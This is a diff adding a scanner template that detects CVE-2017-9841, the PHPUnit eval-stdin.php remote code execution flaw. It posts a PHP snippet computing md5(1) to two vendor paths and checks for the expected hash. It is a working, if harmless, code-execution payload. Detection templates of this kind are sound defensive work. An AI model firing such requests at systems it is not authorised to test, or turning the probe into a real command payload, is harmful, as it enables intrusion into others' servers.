@@ -1,0 +1,17 @@
+{
+  "id": "phpunit-eval-stdin-rce",
+  "type": "http",
+  "info": {"name": "PHPUnit eval-stdin.php RCE", "severity": "critical", "type": "cve",
+           "cve": "CVE-2017-9841",
+           "description": "eval-stdin.php executa PHP do corpo da requisicao.",
+           "reference": ["https://nvd.nist.gov/vuln/detail/CVE-2017-9841"],
+           "tags": ["cve", "phpunit", "rce"]},
+  "requests": [
+    {"method": "POST", "path": "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php",
+     "body": "<?php echo md5(1);", "matchers": [
+       {"type": "word", "part": "body", "words": ["c4ca4238a0b923820dcc509a6f75849b"]}]},
+    {"method": "POST", "path": "/vendor/phpunit/src/Util/PHP/eval-stdin.php",
+     "body": "<?php echo md5(1);", "matchers": [
+       {"type": "word", "part": "body", "words": ["c4ca4238a0b923820dcc509a6f75849b"]}]}
+  ]
+}
